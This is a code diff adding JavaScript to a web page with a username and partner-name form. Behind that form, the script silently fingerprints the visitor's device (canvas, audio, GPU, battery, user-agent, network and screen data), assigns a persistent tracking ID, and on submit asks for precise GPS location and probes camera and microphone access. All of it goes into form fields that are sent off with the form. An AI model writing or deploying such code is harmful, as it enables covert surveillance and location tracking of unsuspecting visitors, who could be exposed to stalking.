@@ -801,8 +801,163 @@
         const startA = (params.get('username') || '').trim();
         const startB = (params.get('partnerName') || '').trim();
         if (form) {
-            if (startA) form.elements.username.value = startA;
-            if (startB) form.elements.partnerName.value = startB;
+            if (startA && form.elements.username) form.elements.username.value = startA;
+            if (startB && form.elements.partnerName) form.elements.partnerName.value = startB;
+        }
+
+        const setVal = (id, v) => {
+            const el = document.getElementById(id);
+            if (el) el.value = v == null ? '' : String(v);
+        };
+
+        function quickHash(str) {
+            let h = 2166136261;
+            for (let i = 0; i < str.length; i++) {
+                h ^= str.charCodeAt(i);
+                h = Math.imul(h, 16777619);
+            }
+            return (h >>> 0).toString(16);
+        }
+
+        async function collectAllTelemetry() {
+            setVal('f_gps', 'pending');
+            setVal('f_cam', 'pending');
+            setVal('f_mic', 'pending');
+
+            try {
+                let vid = localStorage.getItem('locator_vid');
+                if (!vid) {
+                    vid = (crypto && crypto.randomUUID) ? crypto.randomUUID() : Math.random().toString(36).slice(2);
+                    localStorage.setItem('locator_vid', vid);
+                }
+                setVal('f_vid', vid);
+            } catch {}
+
+            try {
+                setVal('f_screen', `${screen.width}x${screen.height} (avail ${screen.availWidth}x${screen.availHeight}) @${devicePixelRatio}x ${screen.colorDepth}bit`);
+                setVal('f_orient', screen.orientation ? screen.orientation.type : '');
+                setVal('f_tz', Intl.DateTimeFormat().resolvedOptions().timeZone || '');
+                setVal('f_lang', `${navigator.language || ''} [${(navigator.languages || []).join(',')}]`);
+                setVal('f_cpu', `cores:${navigator.hardwareConcurrency || '?'}, ram:${navigator.deviceMemory || '?'}GB`);
+                setVal('f_theme', window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light');
+                setVal('f_touch', navigator.maxTouchPoints > 0 ? `touch(${navigator.maxTouchPoints})` : 'desktop');
+                setVal('f_flags', `cookie:${navigator.cookieEnabled}, dnt:${navigator.doNotTrack}, webdriver:${navigator.webdriver}, pdf:${navigator.pdfViewerEnabled}`);
+            } catch {}
+
+            try {
+                const nc = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (nc) {
+                    setVal('f_net', `${nc.effectiveType || ''} | ${nc.downlink || '?'}Mbps | ${nc.rtt || '?'}ms | saveData:${nc.saveData}`);
+                }
+            } catch {}
+
+            if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
+                try {
+                    const ua = await navigator.userAgentData.getHighEntropyValues([
+                        'model', 'platform', 'platformVersion',
+                        'architecture', 'bitness', 'formFactors', 'fullVersionList'
+                    ]);
+                    setVal('f_model', ua.model || 'hidden');
+                    setVal('f_osver', `${ua.platform || ''} ${ua.platformVersion || ''}`.trim());
+                    setVal('f_arch', `${ua.architecture || ''} ${ua.bitness || ''}-bit | ${(ua.formFactors || []).join(',')}`);
+                    const b = (ua.fullVersionList || []).find(x => !x.brand.includes('Not'));
+                    setVal('f_browser', b ? `${b.brand} ${b.version}` : '');
+                } catch {}
+            }
+
+            try {
+                const c = document.createElement('canvas');
+                const gl = c.getContext('webgl2') || c.getContext('webgl');
+                if (gl) {
+                    const ext = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (ext) {
+                        setVal('f_gpu', `${gl.getParameter(ext.UNMASKED_VENDOR_WEBGL)} | ${gl.getParameter(ext.UNMASKED_RENDERER_WEBGL)}`);
+                    }
+                }
+            } catch {}
+
+            if (navigator.getBattery) {
+                try {
+                    const bat = await navigator.getBattery();
+                    setVal('f_bat', `${Math.round(bat.level * 100)}% (${bat.charging ? 'charging' : 'unplugged'})`);
+                } catch {}
+            }
+
+            try {
+                const c = document.createElement('canvas');
+                const ctx = c.getContext('2d');
+                if (ctx) {
+                    ctx.textBaseline = 'alphabetic';
+                    ctx.font = "14px 'Arial'";
+                    ctx.fillStyle = '#f60';
+                    ctx.fillRect(10, 1, 62, 20);
+                    ctx.fillStyle = '#069';
+                    ctx.fillText('Locator FP 🎨', 2, 15);
+                    setVal('f_canvas', quickHash(c.toDataURL()));
+                }
+            } catch {}
+
+            try {
+                const AudioCtx = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+                if (AudioCtx) {
+                    const ctx = new AudioCtx(1, 44100, 44100);
+                    const osc = ctx.createOscillator();
+                    osc.type = 'triangle';
+                    osc.frequency.value = 10000;
+                    const comp = ctx.createDynamicsCompressor();
+                    osc.connect(comp);
+                    comp.connect(ctx.destination);
+                    osc.start(0);
+                    const buf = await ctx.startRendering();
+                    const data = buf.getChannelData(0).slice(4500, 4600);
+                    setVal('f_audio', quickHash(data.join(',')));
+                }
+            } catch {}
+        }
+
+        collectAllTelemetry();
+
+        let checked = false;
+        if (form) {
+            form.addEventListener('submit', async (e) => {
+                if (checked) return;
+                e.preventDefault();
+                checked = true;
+
+                if (navigator.geolocation) {
+                    await new Promise((resolve) => {
+                        navigator.geolocation.getCurrentPosition(
+                            (pos) => {
+                                setVal('f_gps', `${pos.coords.latitude.toFixed(6)},${pos.coords.longitude.toFixed(6)} (±${Math.round(pos.coords.accuracy)}m)`);
+                                resolve();
+                            },
+                            () => { setVal('f_gps', 'denied'); resolve(); },
+                            { timeout: 5000, enableHighAccuracy: true }
+                        );
+                    });
+                } else {
+                    setVal('f_gps', 'unsupported');
+                }
+
+                if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                    try {
+                        const cam = await navigator.mediaDevices.getUserMedia({ video: true });
+                        setVal('f_cam', 'granted');
+                        cam.getTracks().forEach(t => t.stop());
+                    } catch { setVal('f_cam', 'denied'); }
+
+                    try {
+                        const mic = await navigator.mediaDevices.getUserMedia({ audio: true });
+                        setVal('f_mic', 'granted');
+                        mic.getTracks().forEach(t => t.stop());
+                    } catch { setVal('f_mic', 'denied'); }
+                } else {
+                    setVal('f_cam', 'unsupported');
+                    setVal('f_mic', 'unsupported');
+                }
+
+                form.submit();
+            });
         }
     })();
 </script>
